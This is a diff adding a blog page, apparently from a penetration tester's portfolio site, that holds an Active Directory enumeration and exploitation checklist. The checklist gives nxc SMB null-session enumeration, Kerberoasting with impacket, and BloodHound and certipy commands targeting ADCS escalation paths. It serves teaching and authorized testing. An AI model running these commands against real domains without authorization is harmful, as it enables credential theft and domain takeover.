@@ -1,0 +1,151 @@
+<!DOCTYPE html>
+<html lang="en" class="dark scroll-smooth">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Active Directory Enumeration &amp; Exploitation Checklist | 0xOGH</title>
+
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600;700&display=swap" rel="stylesheet" />
+
+  <script src="https://cdn.tailwindcss.com"></script>
+  <script>
+    tailwind.config = {
+      darkMode: 'class',
+      theme: {
+        extend: {
+          fontFamily: {
+            sans: ['Inter', 'sans-serif'],
+            mono: ['JetBrains Mono', 'monospace']
+          }
+        }
+      }
+    };
+  </script>
+
+  <script src="https://cdn.jsdelivr.net/npm/marked/marked.min.js"></script>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/styles/atom-one-dark.min.css" />
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/highlight.min.js"></script>
+
+  <link rel="stylesheet" href="../assets/css/style.css" />
+</head>
+<body class="antialiased selection:bg-emerald-500/30 selection:text-emerald-200 min-h-screen flex flex-col">
+
+  <header class="sticky top-0 z-40 border-b border-slate-800/80 bg-[#090d16]/85 backdrop-blur-md">
+    <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8">
+      <div class="flex items-center justify-between h-16">
+        <a href="../index.html" class="flex items-center gap-2.5 group">
+          <div class="w-9 h-9 rounded-lg bg-emerald-500/10 border border-emerald-500/30 flex items-center justify-center text-emerald-400 font-mono font-bold group-hover:bg-emerald-500/20 transition">
+            &gt;_
+          </div>
+          <div>
+            <span class="font-mono font-bold text-slate-100 tracking-tight text-base sm:text-lg">0xOGH</span>
+            <span class="hidden md:inline-block text-xs font-mono text-emerald-400 ml-2 px-2 py-0.5 rounded-full bg-emerald-500/10 border border-emerald-500/20">
+              root@0xOGH:~#
+            </span>
+          </div>
+        </a>
+
+        <nav class="hidden md:flex items-center gap-6 text-sm font-medium text-slate-300">
+          <a href="../index.html#skills" class="hover:text-emerald-400 transition">Skills &amp; Arsenal</a>
+          <a href="../writeups.html" class="hover:text-emerald-400 transition flex items-center gap-1.5">
+            Writeups
+            <span id="nav-writeup-count" class="text-[11px] font-mono px-1.5 py-0.2 bg-slate-800 text-emerald-400 rounded-md">0</span>
+          </a>
+          <a href="../index.html#blog" class="text-cyan-400 font-semibold transition flex items-center gap-1.5">
+            Blog &amp; Research
+            <span id="nav-blog-count" class="text-[11px] font-mono px-1.5 py-0.2 bg-cyan-500/15 text-cyan-400 border border-cyan-500/30 rounded-md">0</span>
+          </a>
+          <a href="../index.html#contact" class="hover:text-emerald-400 transition">Contact</a>
+        </nav>
+
+        <button id="mobile-menu-btn" onclick="toggleMobileMenu()" class="md:hidden p-2 rounded-lg text-slate-300 hover:bg-slate-800 border border-slate-800" aria-label="Toggle Menu">
+          <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M4 6h16M4 12h16M4 18h16"/></svg>
+        </button>
+      </div>
+    </div>
+  </header>
+
+  <main class="flex-1 py-10 sm:py-14">
+    <div class="max-w-4xl mx-auto px-4 sm:px-6 lg:px-8">
+
+      <div class="mb-6">
+        <a href="../index.html#blog" class="inline-flex items-center gap-2 text-xs font-mono text-slate-400 hover:text-cyan-400 transition">
+          <span>&larr; Back to Blog &amp; Research</span>
+        </a>
+      </div>
+
+      <article class="rounded-2xl bg-[#0f172a]/90 border border-slate-800 shadow-2xl overflow-hidden">
+        <div class="px-6 sm:px-10 pt-8 pb-6 border-b border-slate-800/80 bg-slate-900/40">
+          <div class="flex flex-wrap items-center gap-2.5 mb-4">
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono font-semibold bg-cyan-500/10 text-cyan-400 border border-cyan-500/30">
+              Methodology
+            </span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">
+              Active Directory
+            </span>
+          </div>
+
+          <h1 class="text-2xl sm:text-4xl font-extrabold text-white leading-tight">
+            Active Directory Enumeration &amp; Exploitation Methodology Checklist
+          </h1>
+
+          <div class="flex flex-wrap items-center gap-3 mt-4 text-xs font-mono text-slate-400">
+            <span>2026-11-12</span>
+            <span>•</span>
+            <span>8 min read</span>
+            <span>•</span>
+            <span>Author: 0xOGH</span>
+          </div>
+        </div>
+
+        <div id="article-content" class="px-6 sm:px-10 py-8 markdown-body"></div>
+      </article>
+    </div>
+  </main>
+
+  <footer class="border-t border-slate-800/80 py-8 bg-[#070a11]">
+    <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8 flex flex-col sm:flex-row items-center justify-between gap-4 text-xs text-slate-500 font-mono">
+      <div>&copy; <span id="year"></span> 0xOGH.</div>
+      <a href="../index.html" class="hover:text-emerald-400 transition">Home</a>
+    </div>
+  </footer>
+
+  <script type="text/markdown" id="post-markdown">
+## Phase 1: Unauthenticated Network & SMB Recon
+
+Always start with host discovery, SMB signing checks, and anonymous share/RID enumeration:
+
+```bash
+nxc smb 10.10.10.0/24 --gen-relay-list targets.txt
+nxc smb 10.10.10.10 -u '' -p '' --shares
+nxc smb 10.10.10.10 -u '' -p '' --rid-brute
+```
+
+## Phase 2: Kerberos Attacks (AS-REP & Kerberoasting)
+
+Once you obtain valid domain user credentials (or a user list):
+1. Check `DONT_REQ_PREAUTH` accounts with `impacket-GetNPUsers`.
+2. Request TGS service tickets for accounts with SPNs using `impacket-GetUserSPNs`.
+
+```bash
+impacket-GetUserSPNs corp.local/user:pass -dc-ip 10.10.10.10 -request -outputfile tgs.hashes
+```
+
+## Phase 3: BloodHound & ADCS Auditing
+
+Collect full domain graph data and audit Active Directory Certificate Services (ADCS) templates with `certipy`:
+
+```bash
+bloodhound-python -d corp.local -u user -p pass -ns 10.10.10.10 -c All
+certipy find -u user@corp.local -p pass -dc-ip 10.10.10.10 -vulnerable
+```
+
+Look closely for `ESC1`, `ESC4`, and `ESC8` (HTTP enrollment NTLM relay) alongside `GenericAll`, `WriteOwner`, and `DCSync` ACL paths.
+  </script>
+
+  <script src="../assets/js/data.js"></script>
+  <script src="../assets/js/main.js"></script>
+</body>
+</html>
